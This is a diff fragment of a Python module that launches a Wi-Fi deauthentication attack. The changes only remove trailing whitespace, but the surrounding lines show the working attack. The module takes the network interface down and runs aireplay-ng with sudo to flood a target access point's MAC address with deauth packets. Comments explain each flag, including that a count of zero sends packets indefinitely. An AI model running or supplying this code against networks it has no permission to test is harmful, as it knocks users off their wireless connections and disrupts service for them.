@@ -79,9 +79,9 @@ try:
     result = sudo_exec(f"ifconfig {interface} down")
     if result.returncode != 0:
         print(f"WARNING: ifconfig down returned code {result.returncode}")
-    
+
     time.sleep(1)
-    
+
     # iwconfig's mode/channel ioctls are the legacy Wireless Extensions
     # (WEXT) API, which the driver in use here doesn't reliably support -
     # `iw` talks over nl80211 instead, which it does support (same fix
@@ -118,7 +118,7 @@ try:
     # Deauth attack command
     print(f"[*] Starting deauth attack...")
     print(f"[*] Command: aireplay-ng -0 {packets} -a {target_mac} {interface}")
-    
+
     # aireplay-ng
     # -0 : Deauth attack
     # packets : Number of deauth packets to send (0 = infinite)
@@ -127,7 +127,7 @@ try:
     # interface : Network interface to use
 
     result = sudo_exec(f"aireplay-ng -0 {packets} -a {target_mac} {interface}")
-    
+
     if result.returncode != 0:
         print(f"ERROR: aireplay-ng failed with return code {result.returncode}")
         print("\nDEBUG INFO:")
@@ -147,4 +147,3 @@ try:
 except Exception as e:
     print(f"ERROR: Deauth module failed: {e}")
     sys.exit(1)
-
